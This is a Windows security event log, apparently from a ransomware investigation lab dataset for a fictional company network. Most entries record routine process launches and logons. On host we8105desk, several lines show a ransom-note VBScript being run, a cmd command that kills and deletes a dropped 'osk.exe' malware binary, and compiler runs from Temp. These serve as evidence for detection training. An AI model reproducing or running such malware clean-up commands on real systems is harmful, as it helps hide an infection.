+2016-08-24 11:15:12,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,iexplore.exe,"""C:\Program Files (x86)\Internet Explorer\iexplore.exe"" SCODEF:2404 CREDAT:79874"
+2016-08-24 11:15:12,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,wscript.exe,"""C:\Windows\System32\WScript.exe"" ""C:\Users\bob.smith.WAYNECORPINC\Desktop\# DECRYPT MY FILES #.vbs"""
+2016-08-24 11:15:29,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,cmd.exe,"/d /c taskkill /t /f /im ""osk.exe"" > NUL & ping -n 1 127.0.0.1 > NUL & del ""C:\Users\bob.smith.WAYNECORPINC\AppData\Roaming\{35ACA89F-933F-6A5D-2776-A3589FB99832}\osk.exe"" > NUL"
+2016-08-24 11:15:29,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,taskkill.exe,"taskkill  /t /f /im ""osk.exe"""
+2016-08-24 11:15:29,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,PING.EXE,ping  -n 1 127.0.0.1
+2016-08-24 11:17:46,4688,we9436srv,kindra.bender,Kindra.Bender,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:17:53,4688,we8515srv,rossana.tomasini,Rossana.Tomasini,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 11:18:18,4688,we6812srv,melba.magnuson,Melba.Magnuson,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:App.AppXwmnqm0nvq2b90pwvr42qmtdjp7cj3w82.mca"
+2016-08-24 11:18:58,4688,we2842srv,sau.acuff,Sau.Acuff,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:20:14,4688,we3191srv,zachariah.ostrem,Zachariah.Ostrem,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 11:20:23,4688,we8673srv,joomla,joomla,-,-,-,-,php-cgi.exe,"""C:\Program Files (x86)\PHP\v5.5\php-cgi.exe"""
+2016-08-24 11:21:20,4688,we2313srv,lida.beaudoin,Lida.Beaudoin,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 11:23:29,4688,we9484srv,lara.culbreth,Lara.Culbreth,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:App.AppXwmnqm0nvq2b90pwvr42qmtdjp7cj3w82.mca"
+2016-08-24 11:29:00,4648,we6215srv,shirly.tuley,Shirly.Tuley,-,-,-,localhost,-,-
+2016-08-24 11:31:41,4688,we8858srv,christia.knobloch,Christia.Knobloch,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 11:35:51,4624,we2453srv,shirly.tuley,Shirly.Tuley,3,192.168.250.100,-,-,-,-
+2016-08-24 11:36:53,4688,we3198srv,guy.donley,Guy.Donley,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:39:43,4624,we9041srv,bob.smith,bob.smith,3,192.168.250.100,-,-,-,-
+2016-08-24 11:39:44,4624,we9041srv,bob.smith,bob.smith,3,192.168.250.100,-,-,-,-
+2016-08-24 11:39:44,4624,we9041srv,bob.smith,bob.smith,3,192.168.250.100,-,-,-,-
+2016-08-24 11:39:44,4624,we9041srv,bob.smith,bob.smith,3,192.168.250.100,-,-,-,-
+2016-08-24 11:42:00,4688,we2419srv,ula.edelen,Ula.Edelen,-,-,-,-,ngentask.exe,"""C:\Windows\Microsoft.NET\Framework\v4.0.30319\NGenTask.exe"" /StopEvent:640"
+2016-08-24 11:43:26,4688,we8495srv,nichelle.windley,Nichelle.Windley,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:45:32,4624,we1864srv,darrell.jacquez,Darrell.Jacquez,3,192.168.250.100,-,-,-,-
+2016-08-24 11:45:51,4688,we1398srv,maritza.aragon,Maritza.Aragon,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:48:12,4688,we9616srv,whitney.downer,Whitney.Downer,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 11:48:29,4688,we6697srv,kitty.kalman,Kitty.Kalman,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:49:26,4688,we5364srv,marguerite.miles,Marguerite.Miles,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:49:37,4624,we2078srv,lesia.raborn,Lesia.Raborn,3,192.168.250.100,-,-,-,-
+2016-08-24 11:53:05,4688,we9459srv,pamala.aguas,Pamala.Aguas,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 11:56:31,4688,we4090srv,kazuko.hummel,Kazuko.Hummel,-,-,-,-,LocationNotificationWindows.exe,C:\Windows\System32\LocationNotificationWindows.exe
+2016-08-24 11:57:15,4688,we7552srv,administrator,Administrator,-,-,-,-,rundll32.exe,"""C:\Windows\system32\RunDll32.exe"" ""C:\Windows\system32\WerConCpl.dll"", LaunchErcApp -queuereportingconsentedonly"
+2016-08-24 11:57:44,4688,we5162srv,davis.marston,Davis.Marston,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 11:57:57,4624,we9276srv,cherelle.nethery,Cherelle.Nethery,3,192.168.250.100,-,-,-,-
+2016-08-24 11:57:59,4688,we9809srv,sharita.burwell,Sharita.Burwell,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:01:04,4688,we6490srv,carita.jasmin,Carita.Jasmin,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:02:20,4648,we5531srv,twanna.catron,Twanna.Catron,-,-,-,localhost,-,-
+2016-08-24 12:03:15,4688,we8153srv,kiesha.stallman,Kiesha.Stallman,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:03:16,4688,we9101srv,larraine.hoeppner,Larraine.Hoeppner,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:03:23,4688,we1159srv,administrator,Administrator,-,-,-,-,rundll32.exe,"""C:\Windows\system32\RunDll32.exe"" ""C:\Windows\system32\WerConCpl.dll"", LaunchErcApp -queuereportingconsentedonly"
+2016-08-24 12:07:25,4688,we4588srv,logan.ureno,Logan.Ureno,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:08:26,4688,we7920srv,gwenn.flatt,Gwenn.Flatt,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:10:37,4624,we5524srv,sana.wanke,Sana.Wanke,3,192.168.250.100,-,-,-,-
+2016-08-24 12:11:07,4624,we7288srv,lekisha.hays,Lekisha.Hays,3,192.168.250.100,-,-,-,-
+2016-08-24 12:11:27,4688,we7890srv,kemberly.hipple,Kemberly.Hipple,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:12:23,4688,we9109srv,eula.kingman,Eula.Kingman,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:14:16,4688,we8960srv,keturah.borden,Keturah.Borden,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:16:49,4688,we5641srv,rosana.mccalister,Rosana.Mccalister,-,-,-,-,ngentask.exe,"""C:\Windows\Microsoft.NET\Framework\v4.0.30319\NGenTask.exe"" /StopEvent:640"
+2016-08-24 12:16:56,4688,we6755srv,kazuko.hummel,Kazuko.Hummel,-,-,-,-,LocationNotificationWindows.exe,C:\Windows\System32\LocationNotificationWindows.exe
+2016-08-24 12:17:19,4688,we4446srv,lida.beaudoin,Lida.Beaudoin,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 12:17:31,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,csc.exe,"""C:\Windows\Microsoft.NET\Framework64\v2.0.50727\csc.exe"" /noconfig /fullpaths @""C:\Users\bob.smith.WAYNECORPINC\AppData\Local\Temp\l62oeljq.cmdline"""
+2016-08-24 12:17:31,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,cvtres.exe,"C:\Windows\Microsoft.NET\Framework64\v2.0.50727\cvtres.exe /NOLOGO /READONLY /MACHINE:IX86 ""/OUT:C:\Users\BOBSMI~1.WAY\AppData\Local\Temp\RES93AA.tmp"" ""c:\Users\bob.smith.WAYNECORPINC\AppData\Local\Temp\CSC93A9.tmp"""
+2016-08-24 12:17:31,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,cvtres.exe,"C:\Windows\Microsoft.NET\Framework64\v2.0.50727\cvtres.exe /NOLOGO /READONLY /MACHINE:IX86 ""/OUT:C:\Users\BOBSMI~1.WAY\AppData\Local\Temp\RES958E.tmp"" ""c:\Users\bob.smith.WAYNECORPINC\AppData\Local\Temp\CSC958D.tmp"""
+2016-08-24 12:17:31,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,cvtres.exe,"C:\Windows\Microsoft.NET\Framework64\v2.0.50727\cvtres.exe /NOLOGO /READONLY /MACHINE:IX86 ""/OUT:C:\Users\BOBSMI~1.WAY\AppData\Local\Temp\RES936C.tmp"" ""c:\Users\bob.smith.WAYNECORPINC\AppData\Local\Temp\CSC936B.tmp"""
+2016-08-24 12:17:31,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,csc.exe,"""C:\Windows\Microsoft.NET\Framework64\v2.0.50727\csc.exe"" /noconfig /fullpaths @""C:\Users\bob.smith.WAYNECORPINC\AppData\Local\Temp\m7m1p90n.cmdline"""
+2016-08-24 12:17:31,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,csc.exe,"""C:\Windows\Microsoft.NET\Framework64\v2.0.50727\csc.exe"" /noconfig /fullpaths @""C:\Users\bob.smith.WAYNECORPINC\AppData\Local\Temp\skj1oiou.cmdline"""
+2016-08-24 12:17:33,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,w32tm.exe,"""C:\Windows\system32\w32tm.exe""  /query /source"
+2016-08-24 12:17:33,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,PING.EXE,"""C:\Windows\system32\PING.EXE""  we9041srv.waynecorpinc.local /n 2"
+2016-08-24 12:17:35,4688,we8105desk,bob.smith,bob.smith,-,-,-,-,w32tm.exe,"""C:\Windows\system32\w32tm.exe""  /stripchart /computer:we9041srv.waynecorpinc.local /dataonly /samples:1"
+2016-08-24 12:21:57,4688,we5641srv,carmelo.birge,Carmelo.Birge,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 12:23:16,4688,we2742srv,alfredia.zeller,Alfredia.Zeller,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:App.AppXmtcan0h2tfbfy7k9kn8hbxb6dmzz1zh0.mca"
+2016-08-24 12:24:08,4688,we4752srv,lida.beaudoin,Lida.Beaudoin,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 12:25:01,4688,we6513srv,davis.marston,Davis.Marston,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 12:25:29,4688,we4716srv,ellyn.baltimore,Ellyn.Baltimore,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:29:59,4688,we5081srv,gwenn.flatt,Gwenn.Flatt,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:App.AppXwmnqm0nvq2b90pwvr42qmtdjp7cj3w82.mca"
+2016-08-24 12:35:38,4688,we9313srv,santina.maupin,Santina.Maupin,-,-,-,-,taskhostw.exe,taskhostw.exe -RegisterUserDevice -NewAccount
+2016-08-24 12:41:34,4624,we3832srv,bebe.pineau,Bebe.Pineau,3,192.168.250.100,-,-,-,-
+2016-08-24 12:44:52,4688,we9861srv,administrator,Administrator,-,-,-,-,rundll32.exe,"""C:\Windows\system32\RunDll32.exe"" ""C:\Windows\system32\WerConCpl.dll"", LaunchErcApp -queuereportingconsentedonly"
+2016-08-24 12:45:02,4688,we4956srv,ayana.england,Ayana.England,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:49:24,4688,we2010srv,kathlyn.olszewski,Kathlyn.Olszewski,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:49:34,4688,we7488srv,gil.rawling,Gil.Rawling,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:50:51,4688,we4504srv,jerri.karner,Jerri.Karner,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 12:52:03,4688,we1553srv,susie.railsback,Susie.Railsback,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 12:52:11,4688,we8120srv,kiesha.stallman,Kiesha.Stallman,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:52:22,4624,we4358srv,berenice.sipe,Berenice.Sipe,3,192.168.250.100,-,-,-,-
+2016-08-24 12:55:12,4688,we6964srv,mathilda.madera,Mathilda.Madera,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:57:07,4688,we9538srv,maritza.aragon,Maritza.Aragon,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 12:57:24,4688,we5193srv,ula.edelen,Ula.Edelen,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:01:52,4688,we3355srv,nydia.bergman,Nydia.Bergman,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 13:02:41,4688,we2686srv,clark.koen,Clark.Koen,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:03:40,4688,we9748srv,jerica.slick,Jerica.Slick,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 13:03:59,4688,we6204srv,truman.kammerer,Truman.Kammerer,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 13:06:08,4688,we7918srv,kazuko.hummel,Kazuko.Hummel,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:15:51,4688,we6953srv,toshia.mourer,Toshia.Mourer,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:App.AppXmtcan0h2tfbfy7k9kn8hbxb6dmzz1zh0.mca"
+2016-08-24 13:16:29,4688,we9748srv,teofila.twigg,Teofila.Twigg,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:19:01,4688,we7527srv,jayna.panton,Jayna.Panton,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:22:59,4688,we3974srv,marvel.milliman,Marvel.Milliman,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 13:23:45,4688,we9641srv,lore.seidell,Lore.Seidell,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 13:28:10,4688,we4430srv,santina.maupin,Santina.Maupin,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:29:06,4624,we7482srv,ferdinand.monteleone,Ferdinand.Monteleone,3,192.168.250.100,-,-,-,-
+2016-08-24 13:29:58,4688,we8427srv,harriette.henshaw,Harriette.Henshaw,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:30:01,4688,we8515srv,florrie.gauthier,Florrie.Gauthier,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:30:52,4624,we6987srv,jerica.slick,Jerica.Slick,3,192.168.250.100,-,-,-,-
+2016-08-24 13:31:32,4688,we1920srv,bob.smith,bob.smith,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 13:31:54,4688,we5185srv,conchita.wolff,Conchita.Wolff,-,-,-,-,LockApp.exe,"""C:\Windows\SystemApps\Microsoft.LockApp_cw5n1h2txyewy\LockApp.exe"" -ServerName:WindowsDefaultLockScreen.AppX7y4nbzq37zn4ks9k7amqjywdat7d3j2z.mca"
+2016-08-24 13:33:18,4688,we4244srv,nichelle.mari,Nichelle.Mari,-,-,-,-,ngentask.exe,"""C:\Windows\Microsoft.NET\Framework64\v4.0.30319\NGenTask.exe"" /StopEvent:980"
+2016-08-24 13:36:07,4688,we3350srv,franklin.sevilla,Franklin.Sevilla,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:39:33,4688,we9748srv,cassandra.boggess,Cassandra.Boggess,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 13:40:50,4688,we2792srv,anya.rayfield,Anya.Rayfield,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 13:40:54,4688,we6513srv,bebe.pineau,Bebe.Pineau,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 13:41:45,4624,we6915srv,moira.hedlund,Moira.Hedlund,11,127.0.0.1,-,-,-,-
+2016-08-24 13:41:47,4624,we4375srv,wilfred.dilworth,Wilfred.Dilworth,3,192.168.250.100,-,-,-,-
+2016-08-24 13:43:10,4688,we9019srv,debby.stmarie,Debby.Stmarie,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 13:43:21,4688,we2220srv,eleni.grasty,Eleni.Grasty,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 13:44:15,4688,we4865srv,jess.simerly,Jess.Simerly,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:47:44,4624,we1510srv,berenice.sipe,Berenice.Sipe,3,192.168.250.100,-,-,-,-
+2016-08-24 13:47:50,4624,we7518srv,alex.carlen,Alex.Carlen,3,192.168.250.100,-,-,-,-
+2016-08-24 13:48:45,4688,we2959srv,marguerite.miles,Marguerite.Miles,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 13:48:53,4624,we6520srv,danita.oatis,Danita.Oatis,3,192.168.250.100,-,-,-,-
+2016-08-24 13:49:33,4688,we3284srv,regine.klein,Regine.Klein,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 13:50:37,4688,we2154srv,logan.ureno,Logan.Ureno,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:50:53,4688,we9266srv,chana.rideout,Chana.Rideout,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:53:22,4688,we4092srv,blythe.madrigal,Blythe.Madrigal,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:53:44,4688,we6873srv,mahalia.kugel,Mahalia.Kugel,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:55:51,4688,we1117srv,shirly.tuley,Shirly.Tuley,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:56:36,4688,we1815srv,my.cockett,My.Cockett,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:57:45,4688,we3271srv,evelina.goodloe,Evelina.Goodloe,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 13:57:50,4688,we5706srv,laronda.kuyper,Laronda.Kuyper,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 14:00:20,4648,we4956srv,brain.bach,Brain.Bach,-,-,-,localhost,-,-
+2016-08-24 14:02:06,4688,we8928srv,neal.sottile,Neal.Sottile,-,-,-,-,taskhostw.exe,taskhostw.exe
+2016-08-24 14:02:18,4688,we5047srv,todd.racette,Todd.Racette,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:04:25,4688,we6874srv,nydia.bergman,Nydia.Bergman,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 14:04:35,4688,we7541srv,laronda.kuyper,Laronda.Kuyper,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 14:05:55,4624,we1625srv,makeda.fierros,Makeda.Fierros,3,192.168.250.100,-,-,-,-
+2016-08-24 14:07:05,4624,we6341srv,fleta.lan,Fleta.Lan,7,-,-,-,-,-
+2016-08-24 14:11:06,4688,we6866srv,hillary.lent,Hillary.Lent,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:13:25,4624,we5951srv,londa.ruddick,Londa.Ruddick,3,192.168.250.100,-,-,-,-
+2016-08-24 14:14:36,4688,we3885srv,lucrecia.nicley,Lucrecia.Nicley,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:16:35,4688,we9825srv,administrator,Administrator,-,-,-,-,rundll32.exe,"""C:\Windows\system32\RunDll32.exe"" ""C:\Windows\system32\WerConCpl.dll"", LaunchErcApp -queuereportingconsentedonly"
+2016-08-24 14:17:50,4624,we1499srv,nichelle.mari,Nichelle.Mari,3,192.168.250.100,-,-,-,-
+2016-08-24 14:18:17,4688,we5432srv,maya.samons,Maya.Samons,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 14:19:42,4688,we8812srv,ruth.bergan,Ruth.Bergan,-,-,-,-,SearchProtocolHost.exe,"""C:\Windows\system32\SearchProtocolHost.exe"" Global\UsGthrFltPipeMssGthrPipe_S-1-5-21-67332772-3493699611-3403467266-110911_ Global\UsGthrCtrlFltPipeMssGthrPipe_S-1-5-21-67332772-3493699611-3403467266-110911 1 -2147483646 ""Software\Microsoft\Windows Search"" ""Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)"" ""C:\ProgramData\Microsoft\Search\Data\Temp\usgthrsvc"" ""DownLevelDaemon""  ""1"""
+2016-08-24 14:19:51,4688,we8400srv,susie.railsback,Susie.Railsback,-,-,-,-,SkypeHost.exe,"""C:\Program Files\WindowsApps\Microsoft.Messaging_2.15.20002.0_x86__8wekyb3d8bbwe\SkypeHost.exe"" -ServerName:SkypeHost.ServerServer"
+2016-08-24 14:21:13,4688,we1796srv,ruth.bergan,Ruth.Bergan,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:21:58,4688,we7631srv,nichelle.mari,Nichelle.Mari,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 14:23:49,4624,we7730srv,lavina.guttierrez,Lavina.Guttierrez,3,192.168.250.100,-,-,-,-
+2016-08-24 14:26:33,4688,we6448srv,florrie.gauthier,Florrie.Gauthier,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:26:54,4624,we3684srv,larraine.hoeppner,Larraine.Hoeppner,3,192.168.250.100,-,-,-,-
+2016-08-24 14:27:00,4688,we5969srv,edmond.rieth,Edmond.Rieth,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 14:34:19,4688,we5207srv,carry.pfeifer,Carry.Pfeifer,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:34:33,4624,we2201srv,marica.oldfield,Marica.Oldfield,3,192.168.250.100,-,-,-,-
+2016-08-24 14:37:35,4688,we2681srv,simonne.kershaw,Simonne.Kershaw,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:43:02,4688,we4799srv,iona.maine,Iona.Maine,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:46:22,4688,we2623srv,isabelle.rosso,Isabelle.Rosso,-,-,-,-,LockApp.exe,"""C:\Windows\SystemApps\Microsoft.LockApp_cw5n1h2txyewy\LockApp.exe"" -ServerName:WindowsDefaultLockScreen.AppX7y4nbzq37zn4ks9k7amqjywdat7d3j2z.mca"
+2016-08-24 14:47:31,4688,we5049srv,melba.magnuson,Melba.Magnuson,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 14:50:36,4688,we1096srv,edmond.rieth,Edmond.Rieth,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:50:47,4688,we2156srv,monte.yelton,Monte.Yelton,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 14:51:25,4688,we1742srv,twanna.catron,Twanna.Catron,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
+2016-08-24 14:52:05,4688,we2976srv,lahoma.monroy,Lahoma.Monroy,-,-,-,-,wifitask.exe,C:\Windows\System32\WiFiTask.exe
+2016-08-24 14:53:16,4688,we9748srv,georgianne.sullivan,Georgianne.Sullivan,-,-,-,-,backgroundTaskHost.exe,"""C:\Windows\system32\backgroundTaskHost.exe"" -ServerName:CortanaUI.AppXy7vb4pc2dr3kc93kfc509b1d0arkfb2x.mca"
+2016-08-24 14:54:49,4688,we9899srv,clorinda.carnell,Clorinda.Carnell,-,-,-,-,dllhost.exe,C:\Windows\system32\DllHost.exe /Processid:{7006698D-2974-4091-A424-85DD0B909E23}
